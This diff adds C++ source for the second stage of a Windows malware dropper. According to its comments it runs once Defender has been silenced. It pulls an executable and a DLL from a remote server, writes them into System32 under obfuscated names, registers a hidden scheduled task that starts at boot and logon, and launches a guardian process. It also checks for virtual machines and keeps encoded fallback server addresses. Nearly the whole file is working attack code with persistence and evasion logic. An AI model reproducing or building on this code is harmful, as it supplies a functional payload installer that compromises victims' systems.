@@ -1,0 +1,229 @@
+#include "../common/rbh_shared.h"
+#include "stage2.h"
+
+// stage2_main.cpp — Stage 2 implementation. Runs under an admin token with
+// Defender already silenced. Pulls host.exe and payload.dll, validates both
+// before the first write, drops them to System32, registers the task, and
+// launches the guardian.
+
+// Entry: in the real chain stage 2 is mapped in memory by Stage 1 — the
+// context arrives through TakeStageHandoff() from the mapped image's DOS
+// header. Direct-run (operator testing) resolves config itself.
+
+namespace {
+
+constexpr DWORD kArtifactRetryDelaysMs[3] = { 5000, 15000, 30000 };
+
+bool PullArtifact(const WCHAR* baseUrl, const WCHAR* path, const WCHAR* key,
+                  std::vector<BYTE>& out, SIZE_T maxBytes) {
+    for (DWORD attempt = 0; attempt < 3; ++attempt) {
+        if (attempt > 0) {
+            for (DWORD waited = 0; waited < kArtifactRetryDelaysMs[attempt - 1]; waited += 100) {
+                SessionSleep(100);
+                if (IsSessionEnding()) return false;
+            }
+        }
+
+        WCHAR url[512] = {0};
+        if (swprintf_s(url, 512, L"%s%s", baseUrl, path) <= 0) return false;
+        if (!HttpGet(url, key, out, maxBytes)) {
+            SecureZeroMemory(out.data(), out.size());
+            out.clear();
+            continue;
+        }
+        return true;
+    }
+    return false;
+}
+
+bool BuildSystem32Path(const WCHAR* name, WCHAR* out, size_t cch) {
+    WCHAR systemDir[MAX_PATH_LEN] = {0};
+    UINT len = GetSystemDirectoryW(systemDir, MAX_PATH_LEN);
+    if (!len || len >= MAX_PATH_LEN) return false;
+    return swprintf_s(out, cch, L"%s\\%s", systemDir, name) > 0;
+}
+
+bool WriteSystem32File(const WCHAR* name, const std::vector<BYTE>& data) {
+    WCHAR target[MAX_PATH_LEN] = {0};
+    if (!BuildSystem32Path(name, target, MAX_PATH_LEN)) return false;
+    WCHAR tmp[MAX_PATH_LEN] = {0};
+    if (swprintf_s(tmp, MAX_PATH_LEN, L"%s.tmp", target) <= 0) return false;
+
+    DeleteFileW(tmp);
+    HANDLE file = CreateFileW(tmp, GENERIC_WRITE, 0, NULL,
+                              CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (file == INVALID_HANDLE_VALUE) return false;
+
+    DWORD written = 0;
+    bool ok = WriteFile(file, data.data(), (DWORD)data.size(), &written, NULL) != FALSE &&
+              written == data.size();
+    CloseHandle(file);
+    if (!ok) {
+        DeleteFileW(tmp);
+        return false;
+    }
+
+    // Normal attributes first if replacing an existing file.
+    DWORD attrs = GetFileAttributesW(target);
+    if (attrs != INVALID_FILE_ATTRIBUTES) {
+        SetFileAttributesW(target, FILE_ATTRIBUTE_NORMAL);
+    }
+
+    if (!MoveFileExW(tmp, target, MOVEFILE_REPLACE_EXISTING)) {
+        DeleteFileW(tmp);
+        return false;
+    }
+    // No hidden/system attrs in System32 — no reason to add them.
+    SetFileAttributesW(target, FILE_ATTRIBUTE_NORMAL);
+    return true;
+}
+
+// Side checks stage 2 runs itself after launching as a child process:
+// VM gate + exclusion re-verification. Fail closed — no gate, no install.
+static void Stage1EntrySideChecks(StageContext* ctx) {
+    if (VmDetected()) {
+        // Guest machine that somehow reached stage 2 — refuse everything.
+        ExitProcess(0);
+    }
+    if (!ExclusionVerified()) {
+        // Exclusions didn't survive between stage 1 and now — refuse.
+        ExitProcess(0);
+    }
+    ctx->canInstall = TRUE;
+}
+}  // namespace
+
+extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
+    if (!ctx) return;
+
+    // Locked-down branch: no exclusion, no install. Run the embedded beacon
+    // in memory and hold — nothing touches disk.
+    if (!ctx->canInstall) {
+        // No embedded beacon in this build; the stage binary itself is the
+        // memory-only fallback path for a later revision. Exit clean.
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        SecureZeroMemory(ctx->launchToken, sizeof(ctx->launchToken));
+        return;
+    }
+
+    g_cfg.criticalEnabled = false;
+    if (!GetSystemDriveRoot(g_cfg.systemDrive, 4)) return;
+    if (!GetVolumeSerial(g_cfg.systemDrive, g_cfg.volumeSerial, 16)) return;
+    if (!IsAdmin()) return;  // never persist from a non-admin token
+
+    // Pull both artifacts first; both validated before the first write.
+    std::vector<BYTE> hostBuf;
+    std::vector<BYTE> dllBuf;
+
+    if (!PullArtifact(ctx->baseUrl, ctx->hostPath, ctx->pullKey,
+                      hostBuf, RBH_MAX_HOST_BYTES)) {
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+    if (!ValidatePe64(hostBuf.data(), hostBuf.size(), false)) {
+        SecureZeroMemory(hostBuf.data(), hostBuf.size());
+        SecureZeroMemory(dllBuf.data(), dllBuf.size());
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+
+    if (!PullArtifact(ctx->baseUrl, ctx->dllPath, ctx->pullKey,
+                      dllBuf, RBH_MAX_DLL_BYTES)) {
+        SecureZeroMemory(hostBuf.data(), hostBuf.size());
+        SecureZeroMemory(dllBuf.data(), dllBuf.size());
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+    if (!ValidatePe64(dllBuf.data(), dllBuf.size(), true)) {
+        SecureZeroMemory(hostBuf.data(), hostBuf.size());
+        SecureZeroMemory(dllBuf.data(), dllBuf.size());
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+
+    // Both validated — now write.
+    WCHAR guardianName[64] = {0};
+    WCHAR payloadName[60] = {0};
+    StreamDecodeWide(kGuardianName, sizeof(kGuardianName), guardianName, 64);
+    StreamDecodeWide(kPayloadName, sizeof(kPayloadName), payloadName, 60);
+    if (!guardianName[0] || !payloadName[0]) return;
+
+    if (!WriteSystem32File(guardianName, hostBuf)) {
+        SecureZeroMemory(hostBuf.data(), hostBuf.size());
+        SecureZeroMemory(dllBuf.data(), dllBuf.size());
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+    if (!WriteSystem32File(payloadName, dllBuf)) {
+        SecureZeroMemory(hostBuf.data(), hostBuf.size());
+        SecureZeroMemory(dllBuf.data(), dllBuf.size());
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+
+    SecureZeroMemory(hostBuf.data(), hostBuf.size());
+    SecureZeroMemory(dllBuf.data(), dllBuf.size());
+
+    // Scheduled task — hidden, boot+logon, restart policy, guardian path.
+    WCHAR guardianPath[MAX_PATH_LEN] = {0};
+    if (!BuildSystem32Path(guardianName, guardianPath, MAX_PATH_LEN)) {
+        SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+        return;
+    }
+    CreateGuardianTask(guardianPath);
+
+    // First run through the same path the task uses. Ready event keeps the
+    // launch from racing the task registration.
+    HANDLE readyEvent = CreateReadyEvent();
+    LaunchGuardian(guardianPath, &readyEvent);
+    SafeCloseHandle(readyEvent);
+
+    SecureZeroMemory(ctx->pullKey, sizeof(ctx->pullKey));
+    SecureZeroMemory(ctx->launchToken, sizeof(ctx->launchToken));
+}
+
+int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
+    g_cfg.criticalEnabled = false;
+    if (!GetSystemDriveRoot(g_cfg.systemDrive, 4)) return 0;
+    if (!GetVolumeSerial(g_cfg.systemDrive, g_cfg.volumeSerial, 16)) return 0;
+
+    // Mapped-in path: Stage 1 wrote its StageContext into this image's DOS
+    // header before entering us. Non-NULL means we are running from memory.
+    StageContext* handed = TakeStageHandoff();
+    if (handed) {
+        Stage2Entry(handed);
+        return 0;
+    }
+
+    // Direct-run path (operator testing): resolve everything ourselves.
+    StageContext ctx = {};
+    BOOL hasTlsPin = FALSE;
+    BYTE tlsPin[32] = {0};
+    if (!HttpGetGithubConfig(ctx.baseUrl, 256, ctx.pullKey, 128, tlsPin, &hasTlsPin)) {
+        StreamDecodeWide(kVpsBaseFallback, sizeof(kVpsBaseFallback), ctx.baseUrl, 256);
+        StreamDecodeWide(kPullKeyFallback, sizeof(kPullKeyFallback), ctx.pullKey, 128);
+        if (!ctx.baseUrl[0] || !ctx.pullKey[0]) return 0;
+    }
+    StreamDecodeWide(kLaunchTokenFallback, sizeof(kLaunchTokenFallback), ctx.launchToken, 64);
+
+    Manifest manifest = {};
+    if (!HttpGetManifest(ctx.baseUrl, ctx.pullKey, manifest)) {
+        SecureZeroMemory(ctx.pullKey, sizeof(ctx.pullKey));
+        SecureZeroMemory(ctx.launchToken, sizeof(ctx.launchToken));
+        return 0;
+    }
+    wcsncpy_s(ctx.stage2Path, manifest.stage2Path, _TRUNCATE);
+    wcsncpy_s(ctx.hostPath, manifest.hostPath, _TRUNCATE);
+    wcsncpy_s(ctx.dllPath, manifest.dllPath, _TRUNCATE);
+    wcsncpy_s(ctx.buildId, manifest.buildId, _TRUNCATE);
+    if (ctx.launchToken[0] == L'\0') {
+        wcsncpy_s(ctx.launchToken, manifest.launchToken, _TRUNCATE);
+    }
+
+    // Stage 2 was launched by stage 1 only after the exclusion gate passed,
+    // and it re-verifies here anyway — the gate is cheap and fail-closed.
+    Stage1EntrySideChecks(&ctx);
+
+    Stage2Entry(&ctx);
+    return 0;
+}
